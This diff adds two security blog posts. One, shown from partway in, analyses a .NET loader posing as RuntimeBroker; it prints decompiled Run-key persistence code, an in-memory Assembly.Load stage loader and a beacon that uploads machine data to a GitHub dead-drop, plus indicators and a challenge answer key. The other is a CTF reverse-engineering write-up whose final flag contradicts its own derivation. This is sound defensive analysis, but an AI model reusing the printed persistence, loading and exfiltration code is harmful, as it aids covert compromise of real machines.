++Two details worth noticing. First, the gate is the `IsDefaultAppDomain` check: the payload only runs when the DLL sits in the default application domain, which keeps it from firing twice in nested domains. Second, the method is named `InitializeNewDomain` — file that name away, because the loader goes looking for that exact method name in its second stage later.
++
++### Step 2: The strings are a blob, and the blob is a one-liner
++
++Browsing the deobfuscated code, you won’t find a single readable string — no URLs, no registry paths, no messages. Everything lives in an encrypted blob of 3,803 bytes that the string class’s static constructor copies out of the file’s data section and decrypts in place, byte by byte.
++
++In IL the loop looks intimidating. In C# it collapses to one line:
++
++```csharp
++for (int i = 0; i < blob.Length; i++)
++    blob[i] = (byte)(blob[i] ^ i ^ 0xAA);
++```
++
++Every byte is XORed with its own index and with the constant `0xAA`. That’s all. One more detail the challenge asks about and that’s easy to scroll past: right before filling the pool, the constructor allocates a string cache array of **158** elements.
++
++Since the whole algorithm is one line, we can replay it offline without ever touching the malware. This script reads the blob straight out of the file and decrypts it:
++
++```python
++import dnfile
++
++pe = dnfile.dnPE("challenge")
++rva = pe.net.mdtables.FieldRva.rows[0].Rva
++offset = pe.get_offset_from_rva(rva)
++blob = pe.__data__[offset:offset + 3803]
++
++plain = bytes((blob[i] ^ (i & 0xff) ^ 0xaa) & 0xff for i in range(len(blob)))
++print(plain[:120])
++```
++
++And the output:
++
++```text
++b'Fatal exceptionSOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"Executable is already persisted in registry.Executable pers...'
++```
++
++Registry paths, persistence status messages — and further in, the GitHub API URLs, JSON templates and file names the loader will use. From this point on the sample isn’t a black box anymore: every string it will ever display or request sits in this pool, and we hold the key.
++
++### Step 3: A fingerprint built from your machine
++
++`Class4` answers a question every C2 operator eventually asks: *which machine am I talking to?* The recipe:
++
++```csharp
++public static string Fingerprint(string marker = null)
++{
++    SecurityIdentifier user = WindowsIdentity.GetCurrent().User;
++    string sid = (user != null && user.Value != null) ? user.Value : "unknown";
++    string combined = sid + Environment.MachineName
++                          + (Environment.UserDomainName ?? "local");
++    return SHA256Hex(marker + combined).Substring(0, 16).ToLower();
++}
++```
++
++Take the campaign marker `Peaky Blinders 2.1`, append the current user’s Windows SID, the machine name and the user domain, hash it all with SHA-256 and keep the **first 16 lowercase hex characters**. Same machine, same fingerprint, every time — the operator can track each victim as a separate identity in its GitHub dead-drop without storing anything on disk.
++
++The challenge supplies test inputs (SID `S-1-5-21-1111111111-2222222222-3333333333-1001`, machine `LAB-PC`, domain `LAB`) and asks for the result:
++
++```python
++import hashlib
++
++s = ('Peaky Blinders 2.1'
++     + 'S-1-5-21-1111111111-2222222222-3333333333-1001'
++     + 'LAB-PC' + 'LAB')
++print(hashlib.sha256(s.encode()).hexdigest()[:16])
++```
++
++```text
++81e2a1d86b1f083b
++```
++
++### Step 4: Two timers and a Run key
++
++The main routine wires up two timers and lets them do all the recurring work:
++
++- 63,000 ms (63 seconds) — the C2 / module-refresh cycle
++- 120,000 ms (2 minutes) — the persistence watchdog, which later re-arms itself to 3,600,000 ms, once an hour
++
++Timers are a quietly clever choice. Nothing loops aggressively; the malware just works on a schedule and sleeps in between, which looks harmless in any process view.
++
++The watchdog is textbook Run-key persistence:
++
++```csharp
++private static void Watchdog(object sender, ElapsedEventArgs e)
++{
++    timer_1.Stop();
++    string runKey = "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run";
++    if (File.Exists(installPath))
++    {
++        RegistryKey key = Registry.CurrentUser.OpenSubKey(runKey, true);
++        if (key != null && !ValueExists(key, "MicrosoftRuntime", "\"" + installPath + "\""))
++            key.SetValue("MicrosoftRuntime", "\"" + installPath + "\"");
++    }
++    timer_1.Interval = 3600000.0;   // check again in an hour
++    timer_1.Start();
++}
++```
++
++The hive is `HKEY_CURRENT_USER` (via `Registry.CurrentUser` — no admin rights needed), the value name is `MicrosoftRuntime`, and it points at:
++
++```text
++%LOCALAPPDATA%\Microsoft\RuntimeBrokers\RuntimeBroker.exe
++```
++
++This is where the masquerading shows its intent. Windows ships a perfectly legitimate `RuntimeBroker.exe` in System32 — it brokers permissions for Store apps. This copy lives in an AppData folder that *sounds* official, is named like the real one, and registers itself under a value name that sounds like a Microsoft component. The namespace plays along too: the entry class is `RuntimeBroker.Init`. The impersonated process is `RuntimeBroker`, and everything about the sample is dressed to make a glance at Task Manager boring.
++
++### Step 5: Loading stage two straight into memory
++
++The 63-second timer looks for a file named `RuntimeBrokerApi.dll` next to the fake `RuntimeBroker.exe`. If it’s there, the loader fetches a password from its GitHub dead-drop — a file named `Lic.txt` — and uses it to decrypt the module. A dead-drop is exactly what it sounds like: a spot where the operator leaves data for the malware to collect, the digital version of a park bench with a loose brick.
++
++The crypto is worth writing down. The AES key is the SHA-256 of the password, and the IV is simply the first 16 bytes of that same digest:
++
++```csharp
++byte[] key = SHA256.Create().ComputeHash(Encoding.UTF8.GetBytes(password));
++byte[] iv  = new byte[16];
++Array.Copy(key, iv, 16);        // IV = first 16 bytes of the key
++aes.Key = key;
++aes.IV  = iv;
++```
++
++Then comes my favorite part of the whole sample:
++
++```csharp
++internal static bool LoadModule(string path, string password)
++{
++    foreach (Type type in Assembly.Load(DecryptFile(path, password)).GetTypes())
++    {
++        MethodInfo method = type.GetMethod("InitializeNewDomain",
++            BindingFlags.Instance | BindingFlags.Public | BindingFlags.NonPublic);
++        if (method != null)
++        {
++            object obj = Activator.CreateInstance(type);
++            method.Invoke(obj, new object[] { new AppDomainSetup() });
++            return true;
++        }
++    }
++    return false;
++}
++```
++
++`Assembly.Load` takes the decrypted bytes and loads them **directly into memory** — the plaintext second stage never touches the disk. Reflection then hunts each exported type for a method named `InitializeNewDomain` (there’s that name again, mirroring the entry class) and invokes it. The same startup trick from Step 1, reused for stage two. If an antivirus later scans the folder, it finds only an encrypted blob with no obvious meaning.
++
++### Step 6: GitHub as C2 — calling home and taking orders
++
++The configuration sits at the top of `Class0`: an owner (`PeakyBlinders-TM`), a repository (`myLic`) and a hardcoded GitHub personal access token. The token is redacted here on purpose — if you ever find a live credential in a sample, treat it as an incident and get it revoked, don’t republish it.
++
++#### Calling home
++
++A beacon is the regular “I’m alive” message malware sends back. This one builds the report from the machine name, user, logon server, the anti-sandbox results, the persistence status and a timestamp, Base64-encodes it, and pushes it through GitHub’s Contents API:
++
++```csharp
++string address = "https://api.github.com/repos/" + owner + "/" + repo
++               + "/contents/" + fileName;
++byte[] response = webClient.UploadData(address, "PUT", Encoding.ASCII.GetBytes(body));
++```
++
++The upload verb is `PUT`. And notice the field label inside the report body:
++
++```text
++"\r\n\r\nPersistance: ", persistenceStatus,
++```
++
++`Persistance` — missing an “i”. The author misspelled it in code, which means that exact typo ships in every beacon this family ever sent, and it makes a lovely unique search string. Analysts learn to love other people’s typos.
++
++One more survival detail: if GitHub answers 401 Unauthorized, the loader doesn’t crash or panic. It probes a well-known public repository — `Microsoft/vscode` — to work out whether the problem is its own token:
++
++```csharp
++if (httpWebResponse.StatusCode == HttpStatusCode.Unauthorized)
++{
++    if (!CheckRepo("Microsoft", "vscode", useSearchApi))
++        Thread.Sleep(3600000);   // token is dead; nap for an hour
++    return true;
++}
++```
++
++If even the public probe fails, the token really is revoked, and the loader sleeps instead of hammering the API.
++
++#### Taking orders
++
++Receiving instructions is sneakier. The loader searches the repo’s issues for ones dated today, using the format `yyyyMMdd`:
++
++```csharp
++string today = DateTime.Today.ToString("yyyyMMdd");
++string query = "https://api.github.com/search/issues?q=" + today
++             + "+repo:" + owner + "/" + repo + "+type:issue";
++```
++
++Then it rips data out of an HTML comment:
++
++```text
++Match match = Regex.Match(body, "<!--(.*?)-->", RegexOptions.Singleline);
++```
++
++On GitHub, an HTML comment is invisible when the issue renders — a perfect hiding place in plain sight. The captured text is encrypted like Russian dolls: the key is `MD5(date + fingerprint)`, the IV is `MD5(key)`, and there are **five passes** of AES-CBC, each one peeling a Base64+AES layer.
++
++After decryption, the loader parses three settings out of the plaintext: `Owner=`, `LicRepo=` and `LicToken=` — and `LicToken` carries the rotated personal access token. Think about that for a second: the operator can move the whole infrastructure to a new account without touching the binary. The malware updates its own address book.
++
++The challenge asks us to decrypt a supplied blob with date `20261017` and fingerprint `0123456789abcdef`:
++
++```python
++import hashlib, base64
++from Crypto.Cipher import AES
++from Crypto.Util.Padding import unpad
++
++blob = "x8LUL4jELvAqN00Lol1YekG5UE7SgUpJfmfdAwbYkcVhqFrgP2lwmqOk85JeEqOrVRtTi9SmixFIQIqSppya2hOOREfih5HQfJ+rDPo4RaHlCmr5kGdrloaF2dCdiInPuv8m2f9h2rCKuqSmS8gv9w=="
++key = hashlib.md5(("20261017" + "0123456789abcdef").encode()).digest()
++iv  = hashlib.md5(key).digest()
++
++t = blob
++for i in range(5):
++    t = unpad(AES.new(key, AES.MODE_CBC, iv).decrypt(base64.b64decode(t)), 16).decode()
++    print(f"pass{i + 1}:{t}")
++```
++
++The five layers, peeling away:
++
++```text
++pass 1: /7OUnOOcjnDapGEreGHc2ENHVo/A8eKYZzipL3dSZ054/H2bc764MlaX2rQ3PNpBMzRbdiN6yo3BCpom1nGSIqbrQV6MpfWFKIxSjhqjvFM=
++pass 2: pYgqyQopkdrO+TmJM8Ie9omEeIBDEN44gqIRaRknvpMvcRPNASg4tC3hhkNUqhk5
++pass 3: +hwiXvqRV7DhDGMamrCKB60XwzKwP7pScIS2A+yokOs=
++pass 4: hnq03/03iGWFIp3ldLUAYQ==
++pass 5: Owner=Apollo
++```
++
++Five nested layers, and the innermost one reads `Owner=Apollo`. The date and the fingerprint make the key, the HTML comment hides the ciphertext, and the layers hide the config. None of it needed the malware running — just the algorithm, which we read straight out of the decompiled code.
++
++### Step 7: Paranoid by design — the anti-sandbox checks
++
++A sandbox is an isolated environment analysts use to detonate suspicious files and watch what they do. Malware tries to detect that. `Class2.smethod_0()` runs **11 checks** and appends the results to every beacon — and, oddly, the alarms don’t stop anything. The loader reports them and keeps going anyway, like a pilot logging turbulence.
++
++- Parent process. A WMI query against Win32_Process finds the parent; a parent containing explorer is treated as legitimate. If you double-click something, Explorer is your parent — automated detonation systems are rarely so lucky.
++- Virtual hardware. The video controller name is checked for virtual, vmware or vbox.
++- Resources. Fewer than 2 processors, less than 2 GB of RAM, or a fixed disk under 50 GB all raise alarms. Real user machines are fat; sandboxes are cheap.
++- Known VM services, registry keys and driver files.
++- Analysis tools. Anything resembling wireshark, procmon or x64dbg in the process list.
++- Timing. Sleep 1 second, measure how long it actually took. Anything between 900 and 1,100 ms counts as normal — so the largest “healthy” value is 1,100 ms. Virtual machines with clock drift blow right past it.
++
++None of these checks is exotic, and that’s the point: cheap checks, run together, catch the majority of automated sandboxes.
++
++### Step 8: The whole chain, end to end
++
++Pulling the threads together, here is the sample’s life story:
++
++1. A .NET host loads the DLL; the CLR constructs RuntimeBroker.Init, an AppDomainManager.
++2. InitializeNewDomain confirms it’s the default application domain and calls the main routine.
++3. Two timers start: persistence (2 minutes, then hourly) and the C2 cycle (63 seconds).
++4. The watchdog writes MicrosoftRuntime into HKCU\...\CurrentVersion\Run, pointing at the fake RuntimeBroker.exe.
++5. The C2 timer uploads a beacon to GitHub with PUT — machine info, anti-sandbox results, persistence status.
++6. It reads Lic.txt from the dead-drop repo to get the module password.
++7. RuntimeBrokerApi.dll is decrypted in memory and loaded with Assembly.Load; its InitializeNewDomain runs by reflection.
++8. Daily tasking comes from invisible HTML comments in GitHub issues (five-pass AES), which can rotate the owner, the repo and the token.
++9. When the host exits, the loader uploads a “Windows shutdown/logoff!” beacon on its way out.
++
++That’s the full picture: start quietly, blend in, persist, report to GitHub, fetch instructions, load the next stage. No execution required — just patience and a decompiler.
++
++### Indicators of compromise
++
++If you go hunting for this family, these are the artifacts that matter. The token is intentionally truncated — never republish a live credential:
++
++- Dead-drop repo: https://api.github.com/repos/PeakyBlinders-TM/myLic/contents/Peaky Blinders 2.1/... with per-victim files ending in Inf.txt (beacons), Lic.txt (module password) and Ex.txt
++- Persistence: HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run → value MicrosoftRuntime
++- Expected binaries: %LOCALAPPDATA%\Microsoft\RuntimeBrokers\RuntimeBroker.exe plus RuntimeBrokerApi.dll in the same folder
++- Version marker: Peaky Blinders 2.1
++- Other file: crashlog.txt next to the DLL
++- User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0
++
++### The full answer key
++
++1. AppDomainManager
++2. IsDefaultAppDomain
++3. 158
++4. 0xAA
++5. Peaky Blinders 2.1
++6. 16
++7. MicrosoftRuntime
++8. 63000
++9. 3600000
++10. RuntimeBrokerApi.dll
++11. Lic.txt
++12. InitializeNewDomain
++13. 5
++14. yyyyMMdd
++15. LicToken
++16. <!--(.*?)-->
++17. Persistance
++18. explorer
++19. virtual
++20. 81e2a1d86b1f083b
++21. Owner=Apollo
++22. Microsoft
++23. 1100
++24. 50
++25. RuntimeBroker
++26. Assembly.Load
++27. PUT
++28. Win32_Process
++29. HKEY_CURRENT_USER
++30. GitHub
+diff --git a/src/content/posts/yaoguai-ctf-2025-qualifications.md b/src/content/posts/yaoguai-ctf-2025-qualifications.md
+index 078ae6d..2eb251c 100644
+--- a/src/content/posts/yaoguai-ctf-2025-qualifications.md
++++ b/src/content/posts/yaoguai-ctf-2025-qualifications.md
+@@ -9,6 +9,296 @@ draft: false
+ lang: "en"
+ comment: false
+ ---
+-My solution for the reverse engineering challenge I solved in Yaoguai CTF 2025 Qualifications.
++![](/assets/images/posts/yaoguai-ctf-2025-qualifications/img1.jpg)
+ 
+-[Read it on Medium](https://medium.com/@yousseefmohamed18)
++Hello everyone, today I’ll share my solution for the reverse engineering challenge i’ve solved in Yaoguai CTF 2025 Qualifications.
++
++It’s my first time in CTF competition and i’m happy that i could solve a medium challenge in reverse engineering.
++
++But first thing I’m happy to announce that we have achieved the 13th place among all teams and first place in our university as Cyb3rTron team, special thanks to all my mates.
++
++### NoTraceAllowed
++
++I used IDA pro and ai tools to solve this challenge.
++
++The first challenge was a Linux binary that takes input and compare it after some manipulations with hardcoded bytes to check whether it’s the correct flag or not.
++So, the first thing I did is to check the decompiled code.
++
++```c
++void __noreturn start()
++{
++  signed __int64 v0; // rax
++  signed __int64 v1; // rax
++  int v2; // edx
++  __int64 v3; // rcx
++  char v4; // bl
++  _BYTE *v5; // rax
++  char *v6; // rax
++  __int64 i; // rcx
++  unsigned __int8 *v8; // rax
++  __int64 j; // rcx
++  signed __int64 v10; // rax
++  signed __int64 v11; // rax
++
++  if ( (ptrace(PTRACE_TRACEME, 0, 0) & 0x80u) == 0LL )
++  {
++    v0 = sys_write(1u, buf, 0x10u);
++    v1 = sys_read(0, byte_403054, 0x50u);
++    v3 = 0;
++    v4 = byte_403054[14] ^ 0x81;
++    if ( (byte_403054[14] ^ 0x81) == 0xED )
++    {
++      v5 = byte_403054 + 15;
++      do
++      {
++        v4 ^= *v5;
++        if ( v4 != byte_403039[v3] )
++          goto LABEL_13;
++        ++v3;
++        ++v5;
++      }
++      while ( v3 < 5 );
++      v6 = byte_403054;
++      for ( i = 0; i < 7; ++i )
++      {
++        if ( (__ROR1__(*v6, 2) ^ 0x3F) + 20 != byte_40303E[i] )
++          goto LABEL_13;
++        ++v6;
++      }
++      v8 = (unsigned __int8 *)(byte_403054 + 7);
++      for ( j = 0; j < 6; ++j )
++      {
++        LOWORD(v2) = word_403045[j];
++        if ( 8 * (*v8 + 2) != v2 )
++          goto LABEL_13;
++        ++v8;
++      }
++      v10 = sys_write(1u, aYouWin, 0xAu);
++    }
++    else
++    {
++LABEL_13:
++      v11 = sys_write(1u, aWrongFlag, 0xDu);
++    }
++  }
++  exit(0);
++}
++```
++
++As we can see
++
++The program does the following:
++
++1. **Prompt for Input**: It prints “Enter flag: “ and reads our input.
++2. **Check 1**: XOR check on the 15th character (index 14, since arrays start at 0).
++3. **Check 2**: XOR chain with `byte_403039` for the next 5 characters.
++4. **Check 3**: ROR (rotate right) by 2, then XOR with 0x3F, add 20, and compare with `byte_40303E` for the first 7 characters.
++5. **Check 4**: For the next 6 characters (indices 7 to 12), calculate `8 * (char + 2)` and compare with `word_403045`.
++
++If all checks pass, it prints “You Win!”.
++
++![](/assets/images/posts/yaoguai-ctf-2025-qualifications/img2.jpg)
++
++First of all , we need to get the stored data which the program use to complete the checks
++
++```text
++.data:0000000000403039 ; char byte_403039[5]
++.data:0000000000403039 byte_403039     db 0D9h                 ; DATA XREF: start+79↑r
++.data:000000000040303A                 db 0B4h
++.data:000000000040303B                 db 0D1h
++.data:000000000040303C                 db 0E2h
++.data:000000000040303D                 db 0DAh
++.data:000000000040303E ; char byte_40303E[7]
++.data:000000000040303E byte_40303E     db 0F9h                 ; DATA XREF: start+A9↑r
++.data:000000000040303F                 db    7
++.data:0000000000403040                 db  75h ; u
++.data:0000000000403041                 db  85h
++.data:0000000000403042                 db  7Ah ; z
++.data:0000000000403043                 db 0B8h
++.data:0000000000403044                 db  86h
++.data:0000000000403045 ; __int16 word_403045[7]
++.data:0000000000403045 word_403045     dw 308h                 ; DATA XREF: start+E2↑r
++.data:0000000000403047                 db 0B0h
++.data:0000000000403048                 db    1
++.data:0000000000403049                 db 0A0h
++.data:000000000040304A                 db    3
++.data:000000000040304B                 db 0A8h
++.data:000000000040304C                 db    1
++.data:000000000040304D                 db 0B8h
++.data:000000000040304E                 db    1
++.data:000000000040304F                 db  88h
++.data:0000000000403050                 db    3
++.data:0000000000403051                 db    8
++.data:0000000000403052                 db    3
++.data:0000000000403052 _data           ends
++.data:0000000000403052
++```
++
++I know it seems difficult to read and understand the program , so i used deepseek to make it simple.
++
++```c
++#include <stdio.h>
++#include <stdlib.h>
++#include <stdint.h>
++
++// Data from the decompiled program
++const uint8_t byte_403039[5] = {0xD9, 0xB4, 0xD1, 0xE2, 0xDA};
++const uint8_t byte_40303E[7] = {0xF9, 0x07, 0x75, 0x85, 0x7A, 0xB8, 0x86};
++const uint16_t word_403045[6] = {0x0308, 0x01B0, 0x03A0, 0x01A8, 0x01B8, 0x0388};
++
++// Rotate right helper function
++uint8_t __ROR1__(uint8_t value, int shift) {
++    return (value >> shift) | (value << (8 - shift));
++}
++
++int main() {
++    char input[80];  // 0x50 bytes buffer
++    char buf[16] = "Enter flag: ";  // Assuming this is the prompt
++    
++    printf("%.16s", buf);  // Print first 16 chars of buf
++    
++    if (fgets(input, sizeof(input), stdin)) {
++        // Check 1: XOR check starting at byte 14
++        uint8_t v4 = input[14] ^ 0x81;
++        int valid = (v4 == 0xED);
++        
++        if (valid) {
++            // Check 2: XOR chain with byte_403039
++            for (int i = 0; i < 5 && valid; i++) {
++                v4 ^= input[15 + i];
++                if (v4 != byte_403039[i]) {
++                    valid = 0;
++                }
++            }
++            
++            // Check 3: ROR + XOR check for first 7 bytes
++            for (int i = 0; i < 7 && valid; i++) {
++                if ((__ROR1__(input[i], 2) ^ 0x3F) + 20 != byte_40303E[i]) {
++                    valid = 0;
++                }
++            }
++            
++            // Check 4: 8*(x+2) check for next 6 bytes
++            for (int i = 0; i < 6 && valid; i++) {
++                if (8 * (input[7 + i] + 2) != word_403045[i]) {
++                    valid = 0;
++                }
++            }
++            
++            if (valid) {
++                printf("You Win!\n");
++                return 0;
++            }
++        }
++    }
++    
++    printf("Wrong Flag\n");
++    return 0;
++}
++```
++
++Now let’s dive into the solution ;)
++
++Since we know that the XOR is symmetric, we can get the needed input by XORing 0xED with 0x81 which will give 0x6c which is l.
++
++Check 1: XOR Validation (Byte 14)
++
++```c
++uint8_t v4 = input[14] ^ 0x81;
++valid = (v4 == 0xED);
++```
++
++**Solution:**
++
++```text
++input[14] = 0xED ^ 0x81 = 0x6C ('l')
++```
++
++### Check 2: XOR Chain (Bytes 15–19)
++
++```c
++for (int i = 0; i < 5; i++) {
++    v4 ^= input[15 + i];
++    if (v4 != byte_403039[i]) valid = 0;
++}
++```
++
++**Given Data:**
++`{0xD9, 0xB4, 0xD1, 0xE2, 0xDA}`
++
++**Solution:**
++
++1. `input[15] = 0xED ^ 0xD9 = 0x34 ('4')`
++2. `input[16] = 0xD9 ^ 0xB4 = 0x6D ('m')`
++3. `input[17] = 0xB4 ^ 0xD1 = 0x65 ('e')`
++4. `input[18] = 0xD1 ^ 0xE2 = 0x33 ('3')`
++5. `input[19] = 0xE2 ^ 0xDA = 0x38 ('8')`
++
++**Result:** `4me38`
++
++### Check 3: ROR+XOR (Bytes 0–6)
++
++```c
++if ((__ROR1__(input[i], 2) ^ 0x3F) + 20 != byte_40303E[i]) valid = 0;
++```
++
++**Given Data:**
++`{0xF9, 0x07, 0x75, 0x85, 0x7A, 0xB8, 0x86}`
++
++**Solution Steps:**
++
++1. Compute `(__ROR1__(input[i], 2) = (byte_40303E[i] - 20) ^ 0x3F`
++2. Reverse ROR with ROL (rotate left by 2)
++
++**Calculations:**
++
++```text
++i byte_40303E -20 ^0x3F ROL(2) Char
++0   0xF9      0xE5 0xDA 0x6B  'k'
++1   0x07      0xF3 0xCC 0x33  '3'
++2   0x75      0x61 0x5E 0x7A  'z'
++3   0x85      0x71 0x4E 0x39  '9'
++4   0x7A      0x66 0x59 0x65  'e'
++5   0xB8      0xA4 0x9B 0x6E  'n'
++6   0x86      0x72 0x4D 0x35  '5'
++```
++
++**Result:** `k3z9en5`
++
++### Final Flag Construction
++
++Combining all parts:
++
++- `input[0..6] = "k3z9en5"`
++- `input[7..12] = "_4r35o"`
++- `input[14] = 'l'`
++- `input[15..19] = "4me38"`
++
++Since `input[13]` is unchecked, we assume it is part of the flag (e.g., an underscore `_` for readability).
++
++### Final Flag:
++
++```text
++k3z9en5_4r35o_l4me38
++```
++
++### Verification
++
++1. **Length**: 20 bytes (`0..19`).
++2. **No extra newline**: Ensure `fgets` doesn't append `\n`.
++3. **All checks pass**:
++
++- XOR check on `input[14] = 'l'` ✔
++- XOR chain on `"4me38"` ✔
++- ROR + XOR on `"k3z9en5"` ✔
++- Arithmetic check on `"_4r35o"` ✔
++
++When you input “`k3z9en5_4r35o_l4me38`” you get the response “You Win!”.
++
++Since the format of flag is “YAO{flag}”
++
++The final result is : “YAO{k3z9n5_4r35o_l4me38}”
++
++![](/assets/images/posts/yaoguai-ctf-2025-qualifications/img3.jpg)
++
++Thanks for your time ;)
